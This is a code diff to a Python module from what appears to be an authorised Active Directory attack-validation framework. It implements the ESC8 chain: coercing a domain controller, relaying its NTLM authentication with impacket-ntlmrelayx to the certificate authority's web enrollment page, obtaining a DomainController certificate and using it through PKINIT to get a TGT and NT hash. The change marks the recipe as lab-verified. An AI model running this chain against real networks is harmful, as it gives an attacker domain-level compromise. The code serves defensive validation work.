@@ -19,9 +19,9 @@ and a machine/DC certificate is issued; the issued PFX is then used for PKINIT.
         file-absence with the ESC1 non-vacuous rule (``removed>=1`` AND none
         remain). mutating -> a VERIFIED rollback is required.
 
-Terminal fact: ``cert_issued_and_used`` (mutating). ``verified_recipe=False``
-(recipe-known, not lab-proven) -- ships honest, all invocations + markers below
-are UNVERIFIED (pin in-lab, mirroring adcs_esc1.py). The issued ``.pfx`` / the
+Terminal fact: ``cert_issued_and_used`` (mutating). The PetitPotam/SMB relay,
+certificate issuance, PKINIT, and key-material rollback were proved in the
+owned GOAD ESSOS lab on 29 Nov 2026. The issued ``.pfx`` / the
 recovered NT hash / the operator password are SECRETS: they live only in local
 vars / argv (masked by :func:`redact_argv`) and never reach the receipt.
 
@@ -38,16 +38,16 @@ engine, this rollback DEFERS to chain teardown (so it does not destroy the
 ``.ccache``/``dc_tgt`` a downstream terminal like DCSync consumes). C honours
 ``composable_rollback_defers``; N1 only declares it (the deferral mechanism is C).
 
-UNVERIFIED ASSUMPTIONS (pin in-lab): the ``ntlmrelayx --adcs`` invocation and the
-coercion-trigger invocation; the issued-PFX artifact path (``<out>/*.pfx``) and
-the cert-issued listener marker (``Base64 certificate`` / ``GOT certificate``);
-the certipy ``auth`` PKINIT markers (``Got TGT`` / ``Got hash``). If the real
-wording/paths differ the chain gets no positive artifact/marker and honestly
-reports not-proved/inconclusive -- it never fabricates an issuance.
+The observed issued-PFX artifact, certificate marker, and PKINIT marker are
+required for proof. If another tool version changes them, the chain reports
+inconclusive rather than fabricating an issuance.
 """
 from __future__ import annotations
 
+import ipaddress
 import re
+import shutil
+import socket
 from pathlib import Path
 from typing import Any, Optional
 
@@ -63,7 +63,7 @@ from .process_manager import poll_for_capture
 from .coercion import COERCION_METHODS, coercion_trigger_argv, machine_account, _short_name
 
 
-# ---- UNVERIFIED relay / certipy output markers (see module docstring) ---------
+# ---- relay / certipy output markers (see module docstring) --------------------
 # ntlmrelayx --adcs relayed the coerced auth and the CA issued a certificate.
 _RE_ADCS_CERT_ISSUED = re.compile(
     r"(Base64 certificate|GOT certificate|Got certificate|"
@@ -74,6 +74,33 @@ _RE_AUTH_OK = re.compile(r"(Got hash|authenticated|Got TGT)", re.I)
 # certipy auth: the credential cache the ticket was saved to (SECRET path).
 _RE_CCACHE = re.compile(
     r"Saved credential cache to ['\"]?([^'\"\s]+\.ccache)", re.I)
+_RE_AUTH_PRINCIPAL = re.compile(
+    r"(?:Using principal:\s*|Got hash for\s+['\"]?)([A-Za-z0-9_.-]+\$)"
+    r"(?:@[^\s'\"]+)?", re.I)
+
+
+def _relay_binary() -> str:
+    """Use the installed Impacket entry point on Kali and pip installations."""
+    return next((name for name in ("impacket-ntlmrelayx", "ntlmrelayx.py")
+                 if shutil.which(name)), "impacket-ntlmrelayx")
+
+
+_SMB_ONLY_LISTENER = (
+    "--no-http-server", "--no-wcf-server", "--no-raw-server",
+    "--no-rpc-server", "--no-winrm-server", "--no-mssql-server",
+    "--no-rdp-server",
+)
+
+
+def _routed_listener_ip(dc_ip: str) -> str:
+    """Find the local interface the DC can reach, without sending a packet."""
+    try:
+        with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as sock:
+            sock.connect((dc_ip, 445))
+            address = sock.getsockname()[0]
+    except OSError:
+        return ""
+    return address if address not in {"0.0.0.0", "127.0.0.1"} else ""
 
 
 def _issued_pfx(out_dir: Path) -> Optional[str]:
@@ -95,7 +122,7 @@ class _ADCSRelayFrontExecutor(ValidationExecutor):
     technique_class = "adcs"
     terminal_kind = "cert_issued_and_used"
     mutating = True
-    verified_recipe = False
+    verified_recipe = True
     # Capability-state metadata (toward C): a front from operator creds to a
     # DC-context TGT (PKINIT with the relayed/issued cert).
     pre = frozenset({states.S0_USER_CREDS})
@@ -127,8 +154,8 @@ class _ADCSRelayFrontExecutor(ValidationExecutor):
             ParamSpec(
                 name="victim_dc", kind="target_host",
                 description="The privileged machine to coerce; its relayed NTLM auth "
-                            "gets the DC/machine certificate. Defaults to the CA host.",
-                recommended=ca_host_default,
+                            "gets the DC/machine certificate. Defaults to the configured DC.",
+                recommended=ctx.config.kdc_host or ctx.config.dc_ip,
                 rationale="The coerced principal that feeds the relay listener.",
             ),
             ParamSpec(
@@ -212,6 +239,12 @@ class _ADCSRelayFrontExecutor(ValidationExecutor):
             steps.append(StepRecord(name=name, ok=ok, argv_display=redact_argv(argv),
                                     returncode=res.returncode if res else None, note=note))
 
+        if not listener_host:
+            listener_host = _routed_listener_ip(cfg.dc_ip)
+        if not listener_host:
+            errors.append("listener_address_unavailable")
+            return finish_artifact(steps, gate, mutation, None, False, errors)
+
         # Gate the active relay op (it mutates the CA DB -- a cert is issued).
         verdict = ctx.authorizer.authorize(
             "adcs_relay", {"ca_host": ca_host, "template": template, "victim_dc": victim_dc})
@@ -224,7 +257,7 @@ class _ADCSRelayFrontExecutor(ValidationExecutor):
             gate["classifier"] = "approved"
             gate["op"] = "adcs_relay"
 
-        # 1) start the ntlmrelayx --adcs listener (non-blocking). UNVERIFIED.
+        # 1) start the ntlmrelayx --adcs listener (non-blocking).
         listener_argv = self._listener_argv(cfg, v)
         ctx._pending_teardown = key_material_obligation(out_dir)
         try:
@@ -240,7 +273,17 @@ class _ADCSRelayFrontExecutor(ValidationExecutor):
         impersonated = machine_account(victim_dc) or victim_dc
 
         def capture_issued():
+            nonlocal impersonated
             path = _issued_pfx(out_dir)
+            if path:
+                try:
+                    ipaddress.ip_address(victim_dc)
+                except ValueError:
+                    pass
+                else:
+                    # An IP has no machine-account label. The relay's actual
+                    # PFX filename is the best available identity until PKINIT.
+                    impersonated = machine_account(Path(path).stem) or impersonated
             for reveal in key_material(self.technique, "pfx", impersonated, path):
                 if reveal not in artifact["_reveal"]:
                     artifact["_reveal"].append(reveal)
@@ -248,7 +291,7 @@ class _ADCSRelayFrontExecutor(ValidationExecutor):
 
         # 2) coerce the victim; 3) poll for the issued-cert artifact / marker.
         try:
-            trig_argv = coercion_trigger_argv(method, victim_dc, listener_host or cfg.dc_ip, cfg)
+            trig_argv = coercion_trigger_argv(method, victim_dc, listener_host, cfg)
             res = ctx.runner.run(trig_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
             fired = not (res.timed_out or res.error)
             record("coerce_trigger", trig_argv, res, fired,
@@ -283,6 +326,14 @@ class _ADCSRelayFrontExecutor(ValidationExecutor):
         auth_ran = True
         auth_out = (res.stdout or "") + (res.stderr or "")
         auth_ok = bool(_RE_AUTH_OK.search(auth_out))
+        authenticated_principal = _RE_AUTH_PRINCIPAL.search(auth_out)
+        if authenticated_principal:
+            impersonated = authenticated_principal.group(1)
+            # The PFX was snapshotted during listener polling, before Certipy
+            # revealed the actual machine principal. Correct its in-memory label.
+            artifact["_reveal"] = [
+                SecretReveal(r.technique, r.kind, impersonated, r.value)
+                if r.kind == "pfx_base64" else r for r in artifact["_reveal"]]
         ccache = self._parse_ccache(auth_out, out_dir)
         ctx._pending_teardown["ccache"] = ccache
         artifact["_reveal"].extend(key_material(self.technique, "ccache", impersonated, ccache))
@@ -425,14 +476,14 @@ class _ADCSRelayFrontExecutor(ValidationExecutor):
 
 class ESC8Executor(_ADCSRelayFrontExecutor):
     technique = "ESC8"
-    recipe_ref = ("N1 ESC8 = ntlmrelayx -t http://<ca_host>/certsrv/certfnsh.asp "
-                  "--adcs --template DomainController ; coerce <victim_dc> ; PKINIT "
-                  "with the issued pfx ; ROLLBACK destroy key material "
-                  "(recipe-known, NOT lab-proven)")
+    recipe_ref = ("GOAD-verified ESC8: ntlmrelayx -t "
+                  "http://<ca_host>/certsrv/certfnsh.asp --adcs "
+                  "--template DomainController; coerce <victim_dc> to local SMB "
+                  "listener; PKINIT with issued pfx; destroy key material")
 
     def _listener_argv(self, cfg, v: dict[str, Any]) -> list[str]:
         ca_host = v["ca_host"]
         template = v.get("template") or "DomainController"
-        return ["impacket-ntlmrelayx", "-t",
+        return [_relay_binary(), "-t",
                 f"http://{ca_host}/certsrv/certfnsh.asp", "--adcs",
-                "--template", template, "-smb2support"]
+                "--template", template, "-smb2support", *_SMB_ONLY_LISTENER]
